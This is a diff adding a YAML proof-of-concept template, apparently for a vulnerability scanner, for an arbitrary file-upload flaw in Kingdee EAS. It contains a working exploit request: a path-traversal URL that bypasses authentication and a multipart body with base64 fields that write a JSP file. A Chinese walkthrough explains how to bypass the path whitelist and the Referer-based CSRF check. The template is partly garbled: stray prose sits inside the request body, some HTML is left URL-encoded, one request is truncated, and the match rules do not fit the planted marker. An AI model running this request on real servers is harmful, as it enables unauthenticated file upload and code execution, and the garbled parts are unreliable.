@@ -1,0 +1,124 @@
+Id:
+VulnIde: 'vuln-Tss-4765'
+Name: '金蝶EAS文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/easportal/common/../cMContentServlet?isUseIWebOffice=true'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:52.0) Gecko/20100101 Firefox/52.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,\*/\*;q=0.8
+      Referer: http://xx.xxx.xxx.xx:8080
+      Content-Type: multipart/form-data
+    PostData: |-
+      00000000000000100000000000000930000000000000000000000000000104
+      DBSTEP=REJTVEVQ
+      OPTION=U0FWRUFTSFRNTA==
+      HTMLNAME=ODU3ODU3LmpzcA==
+      DIRECTORY=MQ==
+      ssssssssssssssssssssssssssssssssssssssssssssssssssssssssssssssssss<% out.print("65535"); %>sssssssssssss
+      其中，00000000000000100000000000000930000000000000000000000000000104，代表文件内容的长度是104。
+      Step2：访问执行已经上传的JSP
+      收起
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】金蝶EAS文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E金蝶EAS文件上传漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/\u91d1\u8776EAS\u6587\u4ef6\u4e0a\u4f20\u6f0f\u6d1e.docx" title="金蝶EAS文件上传漏洞.docx"%3E金蝶EAS文件上传漏洞.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  代码分析
+  金蝶EAS对于访问路径的限制有2个：
+  1.路径检验，当访问路径满足cas.client.UrlPattern其中一个时，不会进行身份验证。
+  2.对请求的ticket参数时进行验证，验证通过则可以转发到相应访问页面，校验失败则返回403。
+  所以需要绕过2个地方：isUnFilter需要满足返回true；AttackFilter需要满足条件不让其返回403。
+  第一个比较简单，其中获取uri使用的是request.getRequestURI方法，完全是用户输入的uri，不会对“./”、“../”、“/..;a/”等进行归一化处理。还会用indexOf方法进行字符串判断是否存在，那么可以使用白名单路径+穿越父级路径即可。
+  第二，需要绕过CSRF校验。只要Referer头满足白名单即可。
+  权限绕过之后，在CMContentServlet类的doPost方法会获取HTMLNAME、DIRECTORY等信息来写文件。
+  收起
+  漏洞利用与分析
+  Step1：上传文件
+                  POST /easportal/common/../cMContentServlet?isUseIWebOffice=true HTTP/1.1
+                  Host: xx.xxx.xxx.xx:8080
+                  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:52.0) Gecko/20100101 Firefox/52.0
+                  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,\*/\*;q=0.8
+                  Referer: h
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-5645）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105645
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶EAS文件上传漏洞
+    Description: |
+      【语料描述】金蝶EAS文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E金蝶EAS文件上传漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/\u91d1\u8776EAS\u6587\u4ef6\u4e0a\u4f20\u6f0f\u6d1e.docx" title="金蝶EAS文件上传漏洞.docx"%3E金蝶EAS文件上传漏洞.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      代码分析
+      金蝶EAS对于访问路径的限制有2个：
+      1.路径检验，当访问路径满足cas.client.UrlPattern其中一个时，不会进行身份验证。
+      2.对请求的ticket参数时进行验证，验证通过则可以转发到相应访问页面，校验失败则返回403。
+      所以需要绕过2个地方：isUnFilter需要满足返回true；AttackFilter需要满足条件不让其返回403。
+      第一个比较简单，其中获取uri使用的是request.getRequestURI方法，完全是用户输入的uri，不会对“./”、“../”、“/..;a/”等进行归一化处理。还会用indexOf方法进行字符串判断是否存在，那么可以使用白名单路径+穿越父级路径即可。
+      第二，需要绕过CSRF校验。只要Referer头满足白名单即可。
+      权限绕过之后，在CMContentServlet类的doPost方法会获取HTMLNAME、DIRECTORY等信息来写文件。
+      收起
+      漏洞利用与分析
+      Step1：上传文件
+                      POST /easportal/common/../cMContentServlet?isUseIWebOffice=true HTTP/1.1
+                      Host: xx.xxx.xxx.xx:8080
+                      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:52.0) Gecko/20100101 Firefox/52.0
+                      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,\*/\*;q=0.8
+                      Referer: h
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-5645）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-5645)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-5645). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
